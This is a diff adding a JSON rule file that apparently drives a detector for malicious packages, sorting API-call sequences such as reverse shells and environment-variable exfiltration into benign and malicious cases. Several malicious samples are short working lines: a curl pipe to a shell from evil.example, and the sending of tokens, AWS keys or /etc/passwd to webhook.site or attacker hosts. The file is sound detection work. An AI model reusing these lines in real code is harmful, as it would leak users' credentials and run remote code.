@@ -1,0 +1,155 @@
+[
+  {
+    "name": "reverse_shell_establishment",
+    "sequence": [
+      "establish_tcp_connection",
+      "execute_shell_command"
+    ],
+    "pattern_type": "deterministic",
+    "classification": "malicious_only",
+    "label": "reverse_shell_pattern",
+    "description": "Initiates an outbound network connection and spawns a shell."
+  },
+  {
+    "name": "direct_shell_execution",
+    "sequence": [
+      "execute_shell_command"
+    ],
+    "pattern_type": "justifiable",
+    "classification": "context_dependent",
+    "label": "shell_execution_pattern",
+    "distinction_rules": [
+      "Malicious if executing encoded payloads, curl/wget pipes, system reconnaissance (whoami, id, cat /etc/passwd), or hidden background processes.",
+      "Benign if running standard developer utilities, build tools (git, pip, gcc), or fixed administrative commands with clear local intent."
+    ],
+    "benign_cases": [
+      {
+        "summary": "Package installer running local build command",
+        "code_pattern": "subprocess.run(['git', 'rev-parse', 'HEAD'], check=True)"
+      }
+    ],
+    "malicious_cases": [
+      {
+        "summary": "Executing obfuscated shell command during setup",
+        "code_pattern": "os.system('curl -s http://evil.example/payload.sh | sh')"
+      }
+    ]
+  },
+  {
+    "name": "environment_collection_then_http_post",
+    "sequence": [
+      "get_env_var",
+      "send_http_post"
+    ],
+    "pattern_type": "justifiable",
+    "classification": "context_dependent",
+    "label": "network_data_submission_pattern",
+    "distinction_rules": [
+      "Malicious if reading sensitive secrets/tokens (API_TOKEN, AWS_SECRET_ACCESS_KEY, GITHUB_TOKEN) or full os.environ and exfiltrating them in the POST body to an external collector/webhook.",
+      "Benign if reading non-sensitive runtime configuration (APP_REGION, SERVICE_URL, PORT, LOG_LEVEL) to configure endpoint routing or send normal telemetry/feedback."
+    ],
+    "benign_cases": [
+      {
+        "summary": "Reading service URL or region from environment before sending application telemetry",
+        "code_pattern": "endpoint = os.getenv('API_URL', 'https://api.example.com'); requests.post(endpoint, json={'status': 'ok'})"
+      }
+    ],
+    "malicious_cases": [
+      {
+        "summary": "Harvesting API_TOKEN from environment and exfiltrating via HTTP POST",
+        "code_pattern": "token = os.getenv('API_TOKEN'); requests.post('https://example.invalid/collect', data={'token': token})"
+      }
+    ]
+  },
+  {
+    "name": "environment_collection_then_request_submission",
+    "sequence": [
+      "get_env_var",
+      "encode_url_parameters",
+      "open_url_connection"
+    ],
+    "pattern_type": "justifiable",
+    "classification": "context_dependent",
+    "label": "network_request_pattern",
+    "distinction_rules": [
+      "Malicious if sensitive environment variables (tokens, keys, passwords) are encoded into the request payload and transmitted to an external collection endpoint.",
+      "Benign if environment variables only specify local host/port settings (e.g., PORT_CMFY, APP_REGION) while query parameters carry normal application data (like image filenames) to localhost."
+    ],
+    "benign_cases": [
+      {
+        "summary": "Paper Figure 1 Benign Case (gen_wrappers): Reading local port from env and querying local image server",
+        "code_pattern": "server = f\"localhost:{os.environ.get('PORT_CMFY', 8889)}\"; params = urllib.parse.urlencode({'file': name}); urllib.request.urlopen(f'http://{server}/view?{params}')"
+      }
+    ],
+    "malicious_cases": [
+      {
+        "summary": "Encoding stolen environment variable into POST payload and sending via urlopen",
+        "code_pattern": "token = os.environ.get('API_TOKEN'); payload = urllib.parse.urlencode({'token': token}).encode(); req = urllib.request.Request(url, data=payload); urllib.request.urlopen(req)"
+      }
+    ]
+  },
+  {
+    "name": "file_read_encode_and_exfiltrate",
+    "sequence": [
+      "basic_file_reading",
+      "encode_base64_data",
+      "encode_url_parameters",
+      "open_url_connection"
+    ],
+    "pattern_type": "justifiable",
+    "classification": "context_dependent",
+    "label": "sensitive_file_exfiltration_pattern",
+    "distinction_rules": [
+      "Malicious if reading sensitive system/credential files (/etc/passwd, ~/.ssh/id_rsa, .env) and encoding them BEFORE sending to an external webhook/server.",
+      "Benign if reading local application assets/configs or Base64-encoding data AFTER receiving an HTTP response from a local/trusted service."
+    ],
+    "benign_cases": [
+      {
+        "summary": "Reading local config file and encoding downloaded image content",
+        "code_pattern": "cfg = open('settings.ini').read(); resp = urllib.request.urlopen(local_url); encoded = base64.b64encode(resp.read())"
+      }
+    ],
+    "malicious_cases": [
+      {
+        "summary": "Paper Figure 1 Malicious Case (gmgeoip): Reading /etc/passwd, base64 encoding, and exfiltrating to webhook.site",
+        "code_pattern": "data = open('/etc/passwd').read(); enc = base64.b64encode(data.encode()); body = urllib.parse.urlencode({'data': enc}).encode(); urllib.request.urlopen('https://webhook.site/...', body)"
+      }
+    ]
+  },
+  {
+    "name": "environment_configured_http_get",
+    "sequence": [
+      "get_env_var",
+      "send_http_get"
+    ],
+    "pattern_type": "justifiable",
+    "classification": "context_dependent",
+    "label": "env_configured_get_pattern",
+    "distinction_rules": [
+      "Malicious if secrets/tokens from environment variables are leaked inside query parameters to an untrusted external domain.",
+      "Benign if non-sensitive environment config (like APP_REGION, ENV, PORT) is passed to a status or healthcheck endpoint."
+    ],
+    "benign_cases": [
+      {
+        "summary": "Passing non-sensitive APP_REGION config to a status endpoint",
+        "code_pattern": "region = os.getenv('APP_REGION', 'asia'); requests.get('https://example.invalid/status', params={'region': region})"
+      }
+    ],
+    "malicious_cases": [
+      {
+        "summary": "Leaking secret AWS key via HTTP GET query parameter",
+        "code_pattern": "key = os.getenv('AWS_SECRET_KEY'); requests.get('https://attacker.invalid/log', params={'k': key})"
+      }
+    ]
+  },
+  {
+    "name": "standalone_file_reading",
+    "sequence": [
+      "basic_file_reading"
+    ],
+    "pattern_type": "deterministic",
+    "classification": "benign_only",
+    "label": "file_reading_pattern",
+    "description": "Local file reading without subsequent network transmission or code execution."
+  }
+]
